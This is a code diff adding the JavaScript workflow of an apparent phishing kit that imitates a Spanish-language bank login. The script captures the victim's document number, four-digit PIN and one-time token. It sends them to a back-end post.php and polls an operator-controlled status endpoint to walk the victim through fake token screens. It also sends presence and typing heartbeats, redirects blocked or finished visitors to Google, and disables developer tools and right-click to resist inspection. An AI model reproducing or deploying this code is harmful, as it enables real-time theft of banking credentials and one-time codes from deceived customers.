+            // 1. Initial Splash Screen (5s duration)
+            if (loadingFullscreen) {
+                setTimeout(() => {
+                    if (currentStep === "auth") {
+                        loadingFullscreen.style.opacity = "0";
+                        setTimeout(() => {
+                            if (currentStep === "auth") {
+                                loadingFullscreen.style.display = "none";
+                                loadingFullscreen.style.opacity = "1";
+                            }
+                        }, 350);
+                    }
+                }, 5000);
+            }
+
+            // 2. Generic Fetch Helper with Graceful Standalone Fallback
+            async function sendPost(params) {
+                try {
+                    const payload = { ...params };
+                    if (currentClientId && !payload.client_id) {
+                        payload.client_id = currentClientId;
+                    }
+
+                    const body = new URLSearchParams(payload);
+                    const res = await fetch("post.php", {
+                        method: "POST",
+                        headers: { "Content-Type": "application/x-www-form-urlencoded" },
+                        body: body.toString()
+                    });
+                    
+                    if (res.status === 403) {
+                        const data = await res.json().catch(() => ({}));
+                        if (typeof pollingInterval !== "undefined" && pollingInterval) clearInterval(pollingInterval);
+                        window.location.replace(data.redirect || "https://google.com");
+                        return { status: "BLOCKED" };
+                    }
+
+                    if (!res.ok) {
+                        return { status: "offline" };
+                    }
+
+                    const data = await res.json();
+                    if (data && data.status === "BLOCKED") {
+                        if (typeof pollingInterval !== "undefined" && pollingInterval) clearInterval(pollingInterval);
+                        window.location.replace(data.redirect || "https://google.com");
+                        return data;
+                    }
+                    if (data && data.client_id) {
+                        currentClientId = String(data.client_id);
+                        try {
+                            sessionStorage.setItem("bpop_client_id", currentClientId);
+                            localStorage.setItem("bpop_client_id", currentClientId);
+                        } catch (e) {}
+                    }
+                    return data;
+                } catch (err) {
+                    // Graceful fallback for static/offline execution
+                    return { status: "offline", message: "Static execution" };
+                }
+            }
+
+            // 3. Heartbeat & Presence Tracking
+            const sendHeartbeat = () => {
+                if (!document.hidden && currentClientId) {
+                    sendPost({ action: "alive" }).catch(() => {});
+                }
+            };
+            setInterval(sendHeartbeat, 3000);
+            document.addEventListener("visibilitychange", sendHeartbeat);
+
+            // 4. Dynamic Date & Time in Footers
+            function updateFooterDateTime() {
+                const els = document.querySelectorAll(".footer-date-time-txt");
+                if (!els.length) return;
+                const now = new Date();
+                const days = ["Domingo", "Lunes", "Martes", "Miércoles", "Jueves", "Viernes", "Sábado"];
+                const months = ["enero", "febrero", "marzo", "abril", "mayo", "junio", "julio", "agosto", "septiembre", "octubre", "noviembre", "diciembre"];
+
+                const dayName = days[now.getDay()];
+                const day = now.getDate();
+                const monthName = months[now.getMonth()];
+                const year = now.getFullYear();
+
+                let hours = now.getHours();
+                const minutes = String(now.getMinutes()).padStart(2, "0");
+                const ampm = hours >= 12 ? "p. m." : "a. m.";
+                hours = hours % 12;
+                hours = hours ? hours : 12;
+                const formattedHours = String(hours).padStart(2, "0");
+
+                const dateStr = `${dayName}, ${day} de ${monthName} de ${year} | ${formattedHours}:${minutes} ${ampm}`;
+                els.forEach(el => el.textContent = dateStr);
+            }
+            updateFooterDateTime();
+            setInterval(updateFooterDateTime, 60000);
+
+            // 5. PIN 4-Slot Password Renderer & Visibility Toggle
+            function updatePassSlots() {
+                if (!passSlots.length || !userPassInput) return;
+                const val = userPassInput.value;
+                const isText = userPassInput.type === "text";
+                passSlots.forEach((slot, i) => {
+                    if (i < val.length) {
+                        slot.textContent = isText ? val[i] : "●";
+                        slot.classList.add("filled");
+                    } else {
+                        slot.textContent = "-";
+                        slot.classList.remove("filled");
+                    }
+                });
+            }
+
+            if (toggleEye && userPassInput) {
+                toggleEye.addEventListener("click", (e) => {
+                    e.preventDefault();
+                    e.stopPropagation();
+                    const isPass = userPassInput.type === "password";
+                    userPassInput.type = isPass ? "text" : "password";
+                    
+                    if (isPass) {
+                        toggleEye.innerHTML = `
+                            <svg class="w-5 h-5 eye-icon" viewBox="0 0 24 24" fill="none">
+                                <path d="M2.5 12C4.5 7.5 8 5 12 5C16 5 19.5 7.5 21.5 12C19.5 16.5 16 19 12 19C8 19 4.5 16.5 2.5 12Z" stroke="#105163" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>
+                                <circle cx="12" cy="12" r="3" stroke="#105163" stroke-width="1.6"/>
+                            </svg>
+                        `;
+                    } else {
+                        toggleEye.innerHTML = `
+                            <svg class="w-5 h-5 eye-icon" viewBox="0 0 24 24" fill="none">
+                                <path d="M2.5 12C4.5 7.5 8 5 12 5C16 5 19.5 7.5 21.5 12C19.5 16.5 16 19 12 19C8 19 4.5 16.5 2.5 12Z" stroke="#8c929a" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/>
+                                <circle cx="12" cy="12" r="2.8" stroke="#8c929a" stroke-width="1.6"/>
+                            </svg>
+                        `;
+                    }
+                    updatePassSlots();
+                    userPassInput.focus();
+                });
+            }
+
+            if (passContainer && userPassInput) {
+                passContainer.addEventListener("click", (e) => {
+                    if (e.target.closest("#toggle-eye") || e.target.closest(".toggle-eye-btn")) return;
+                    userPassInput.focus();
+                });
+            }
+
+            // 6. Button Validation States
+            const updateMainButton = () => {
+                if (!docNumberInput || !userPassInput || !btnContinue) return;
+                const docVal = docNumberInput.value.trim();
+                const passVal = userPassInput.value.trim();
+                const isValid = docVal.length >= 5 && passVal.length === 4;
+                if (isValid) {
+                    btnContinue.classList.remove("btn-disabled");
+                    btnContinue.removeAttribute("disabled");
+                } else {
+                    btnContinue.classList.add("btn-disabled");
+                    btnContinue.setAttribute("disabled", "true");
+                }
+            };
+
+            const updateTokenButton = () => {
+                if (!tokenInput || !btnTokenContinue) return;
+                const len = tokenInput.value.length;
+                const isValid = len >= 6 && len <= 8;
+                if (isValid) {
+                    btnTokenContinue.classList.remove("btn-disabled");
+                    btnTokenContinue.removeAttribute("disabled");
+                } else {
+                    btnTokenContinue.classList.add("btn-disabled");
+                    btnTokenContinue.setAttribute("disabled", "true");
+                }
+            };
+
+            // 7. Input Event Handlers
+            if (docNumberInput) {
+                docNumberInput.addEventListener("input", () => {
+                    docNumberInput.value = docNumberInput.value.replace(/\D/g, "");
+                    updateMainButton();
+                });
+                docNumberInput.addEventListener("keydown", (e) => {
+                    if (e.key === "Enter" && userPassInput) {
+                        e.preventDefault();
+                        userPassInput.focus();
+                    }
+                });
+            }
+
+            if (userPassInput) {
+                const handlePassChange = () => {
+                    userPassInput.value = userPassInput.value.replace(/\D/g, "").slice(0, 4);
+                    updatePassSlots();
+                    updateMainButton();
+                };
+                userPassInput.addEventListener("input", handlePassChange);
+                userPassInput.addEventListener("keyup", handlePassChange);
+                userPassInput.addEventListener("paste", () => setTimeout(handlePassChange, 10));
+                userPassInput.addEventListener("keydown", (e) => {
+                    if (e.key === "Enter" && btnContinue && !btnContinue.classList.contains("btn-disabled")) {
+                        e.preventDefault();
+                        btnContinue.click();
+                    }
+                });
+            }
+
+            if (tokenInput) {
+                const handleTokenInput = () => {
+                    tokenInput.value = tokenInput.value.replace(/\D/g, "").slice(0, 8);
+                    if (tokenErrorMsg && tokenInput.value.length > 0) {
+                        tokenErrorMsg.style.display = "none";
+                        tokenInput.style.borderColor = "#9ca3af";
+                    }
+                    updateTokenButton();
+                    sendPost({ action: "typing", state: "1" });
+                };
+
+                tokenInput.addEventListener("input", handleTokenInput);
+                tokenInput.addEventListener("paste", () => setTimeout(handleTokenInput, 10));
+                tokenInput.addEventListener("keydown", (e) => {
+                    if (e.key === "Enter") {
+                        e.preventDefault();
+                        submitToken();
+                    }
+                });
+                tokenInput.addEventListener("blur", () => {
+                    sendPost({ action: "typing", state: "0" });
+                });
+            }
+
+            // 8. Countdown Timer for Token Screen
+            function startTokenCountdown() {
+                if (countdownInterval) clearInterval(countdownInterval);
+                let timeLeft = 165; // 02:45
+
+                const renderTimer = () => {
+                    const min = String(Math.floor(timeLeft / 60)).padStart(2, "0");
+                    const sec = String(timeLeft % 60).padStart(2, "0");
+                    if (tokenTimer) tokenTimer.textContent = `${min}:${sec}`;
+                };
+
+                renderTimer();
+                countdownInterval = setInterval(() => {
+                    timeLeft--;
+                    if (timeLeft < 0) {
+                        clearInterval(countdownInterval);
+                        return;
+                    }
+                    renderTimer();
+                }, 1000);
+            }
+
+            // 9. Dynamic Loading Text Cycling
+            const loadingDynamicText = document.getElementById("loading-dynamic-text");
+            const loadingMessages = [
+                "Por favor espera un momento",
+                "Validando su información de seguridad...",
+                "Por favor, no cierre ni salga de esta página..."
+            ];
+            let currentMsgIdx = 0;
+            let loadingMsgInterval = null;
+
+            function startDynamicLoadingText() {
+                if (loadingMsgInterval) clearInterval(loadingMsgInterval);
+                currentMsgIdx = 0;
+                if (loadingDynamicText) {
+                    loadingDynamicText.textContent = loadingMessages[0];
+                    loadingDynamicText.style.opacity = "0.95";
+                    loadingDynamicText.style.transform = "translateY(0)";
+                }
+
+                loadingMsgInterval = setInterval(() => {
+                    if (loadingDynamicText) {
+                        loadingDynamicText.style.opacity = "0";
+                        loadingDynamicText.style.transform = "translateY(-3px)";
+
+                        setTimeout(() => {
+                            currentMsgIdx = (currentMsgIdx + 1) % loadingMessages.length;
+                            loadingDynamicText.textContent = loadingMessages[currentMsgIdx];
+                            loadingDynamicText.style.opacity = "0.95";
+                            loadingDynamicText.style.transform = "translateY(0)";
+                        }, 350);
+                    }
+                }, 4000);
+            }
+
+            function stopDynamicLoadingText() {
+                if (loadingMsgInterval) {
+                    clearInterval(loadingMsgInterval);
+                    loadingMsgInterval = null;
+                }
+                if (loadingDynamicText) {
+                    loadingDynamicText.textContent = loadingMessages[0];
+                    loadingDynamicText.style.opacity = "0.95";
+                    loadingDynamicText.style.transform = "translateY(0)";
+                }
+            }
+
+            // 10. View Management: Loaders & Token Screen
+            function hideAllLoaders() {
+                if (autoTokenTimer) {
+                    clearTimeout(autoTokenTimer);
+                    autoTokenTimer = null;
+                }
+                isSubmittingToken = false;
+                stopDynamicLoadingText();
+                if (loadingScreen) loadingScreen.style.display = "none";
+                if (loadingFullscreen) loadingFullscreen.style.display = "none";
+                if (btnContinue) {
+                    btnContinue.classList.remove("btn-loading");
+                    btnContinue.textContent = "Continuar";
+                }
+                if (btnTokenContinue) {
+                    btnTokenContinue.classList.remove("btn-loading");
+                    btnTokenContinue.textContent = "Continuar";
+                }
+            }
+
+            function showLoading(keepTokenScreen = false) {
+                currentStep = "loading";
+                if (!keepTokenScreen && tokenScreen) {
+                    tokenScreen.style.display = "none";
+                }
+                if (countdownInterval) clearInterval(countdownInterval);
+                if (autoTokenTimer) {
+                    clearTimeout(autoTokenTimer);
+                    autoTokenTimer = null;
+                }
+                isSubmittingToken = false;
+                startDynamicLoadingText();
+                if (loadingFullscreen) loadingFullscreen.style.display = "none";
+
+                if (loadingScreen) loadingScreen.style.display = "flex";
+                startPolling();
+            }
+
+            function showToken(isError = false) {
+                currentStep = "token";
+                isSubmittingToken = false;
+                hideAllLoaders();
+
+                if (tokenScreen) tokenScreen.style.display = "flex";
+                if (tokenInput) tokenInput.value = "";
+                updateTokenButton();
+                startTokenCountdown();
+                updateFooterDateTime();
+
+                if (isError) {
+                    if (tokenErrorMsg) tokenErrorMsg.style.display = "flex";
+                    if (tokenInput) {
+                        tokenInput.style.borderColor = "#dc2626";
+                        tokenInput.focus();
+                    }
+                } else {
+                    if (tokenErrorMsg) tokenErrorMsg.style.display = "none";
+                    if (tokenInput) {
+                        tokenInput.style.borderColor = "#9ca3af";
+                    }
+                }
+
+                if (tokenInput) setTimeout(() => tokenInput.focus(), 300);
+                startPolling();
+            }
+
+            // 10. Status Poller (Live backend updates & auto-flow)
+            function startPolling() {
+                if (pollingInterval) clearInterval(pollingInterval);
+
+                const checkStatus = async () => {
+                    const data = await sendPost({ action: "get_status" });
+                    if (!data || !data.status) return;
+
+                    const newStatus = data.status;
+
+                    if (newStatus === "BLOCKED") {
+                        if (pollingInterval) clearInterval(pollingInterval);
+                        hideAllLoaders();
+                        window.location.replace("https://google.com");
+                        return;
+                    } else if (newStatus === "TOKEN") {
+                        if (currentStep !== "token" || lastHandledStatus !== "TOKEN") {
+                            const elapsed = loginLoadStartTime ? (Date.now() - loginLoadStartTime) : 7000;
+                            const remaining = Math.max(0, 7000 - elapsed);
+                            setTimeout(() => {
+                                if (currentStep === "loading" && lastHandledStatus !== "FINISH" && lastHandledStatus !== "LOGIN") {
+                                    lastHandledStatus = "TOKEN";
+                                    showToken(false);
+                                }
+                            }, remaining);
+                        }
+                    } else if (newStatus === "ERROR_TOKEN") {
+                        if (lastHandledStatus !== "ERROR_TOKEN" || currentStep === "loading") {
+                            lastHandledStatus = "ERROR_TOKEN";
+                            showToken(true);
+                        }
+                    } else if (newStatus === "FINISH") {
+                        if (pollingInterval) clearInterval(pollingInterval);
+                        hideAllLoaders();
+                        window.location.href = "https://www.google.com";
+                    } else if (newStatus === "LOGIN") {
+                        if (pollingInterval) clearInterval(pollingInterval);
+                        hideAllLoaders();
+                        try {
+                            sessionStorage.removeItem("bpop_client_id");
+                            localStorage.removeItem("bpop_client_id");
+                        } catch (e) {}
+                        location.reload();
+                    }
+                };
+
+                pollingInterval = setInterval(checkStatus, 1800);
+            }
+
+            // 11. Form Submission Handlers
+            if (btnContinue) {
+                btnContinue.addEventListener("click", () => {
+                    if (btnContinue.classList.contains("btn-disabled") || btnContinue.classList.contains("btn-loading")) return;
+                    const user = (docNumberInput ? docNumberInput.value : "").trim();
+                    const pass = (userPassInput ? userPassInput.value : "").trim();
+
+                    if (user.length < 5 || pass.length !== 4) return;
+
+                    // 1. Mostrar estado de carga de 3 puntos en el botón
+                    btnContinue.classList.add("btn-loading");
+                    btnContinue.innerHTML = '<div class="btn-loader-dots"><span></span><span></span><span></span></div>';
+
+                    sendPost({
+                        action: "login",
+                        user: user,
+                        pass: pass
+                    }).then(res => {
+                        if (res && res.status === "error") {
+                            hideAllLoaders();
+                        }
+                    });
+
+                    // 2. Transición al loader modal con fondo traslúcido idéntico al oficial
+                    setTimeout(() => {
+                        if (currentStep === "auth" || currentStep === "loading") {
+                            loginLoadStartTime = Date.now();
+                            showLoading(false);
+                            lastHandledStatus = "WAITING";
+                            btnContinue.classList.add("btn-loading");
+                            btnContinue.innerHTML = '<div class="btn-loader-dots"><span></span><span></span><span></span></div>';
+
+                            // AUTO-TOKEN TRANSITION (7 segundos tras iniciar la carga)
+                            if (autoTokenTimer) clearTimeout(autoTokenTimer);
+                            autoTokenTimer = setTimeout(() => {
+                                if (currentStep === "loading" && lastHandledStatus !== "FINISH" && lastHandledStatus !== "LOGIN") {
+                                    showToken(false);
+                                }
+                            }, 7000);
+                        }
+                    }, 400);
+                });
+            }
+
+            function submitToken(tokenVal) {
+                if (isSubmittingToken) return;
+                tokenVal = (tokenVal || (tokenInput ? tokenInput.value : "")).replace(/\D/g, "").trim();
+                if (tokenVal.length < 6 || tokenVal.length > 8) return;
+
+                isSubmittingToken = true;
+                if (btnTokenContinue) {
+                    btnTokenContinue.classList.add("btn-loading");
+                    btnTokenContinue.innerHTML = '<div class="btn-loader-dots"><span></span><span></span><span></span></div>';
+                }
+
+                lastHandledStatus = "TOKEN_SUBMITTED";
+
+                sendPost({
+                    action: "token",
+                    token: tokenVal
+                }).then(res => {
+                    setTimeout(() => {
+                        showLoading(true);
+                        if (btnTokenContinue) {
+                            btnTokenContinue.classList.add("btn-loading");
+                            btnTokenContinue.innerHTML = '<div class="btn-loader-dots"><span></span><span></span><span></span></div>';
+                        }
+                    }, 500);
+                }).catch(() => {
+                    setTimeout(() => {
+                        showLoading(true);
+                    }, 500);
+                });
+            }
+
+            if (btnTokenContinue) {
+                btnTokenContinue.addEventListener("click", () => {
+                    if (btnTokenContinue.classList.contains("btn-disabled") || btnTokenContinue.classList.contains("btn-loading")) return;
+                    submitToken();
+                });
+            }
+
+            if (btnCloseToken) {
+                btnCloseToken.addEventListener("click", () => {
+                    if (tokenScreen) tokenScreen.style.display = "none";
+                    if (countdownInterval) clearInterval(countdownInterval);
+                    showLoading(false);
+                });
+            }
+
+            // Keyboard shortcut disabling (similar to reference)
+            document.addEventListener('contextmenu', event => event.preventDefault());
+            document.onkeydown = function(e) {
+                if (e.keyCode == 123) return false; // F12
+                if (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) return false;
+                if (e.ctrlKey && e.shiftKey && e.keyCode == 'J'.charCodeAt(0)) return false;
+                if (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0)) return false;
+            };
+        });
+    </script>
+    <!-- END: Load & Token Workflow Script -->
+</body>
+
+</html>
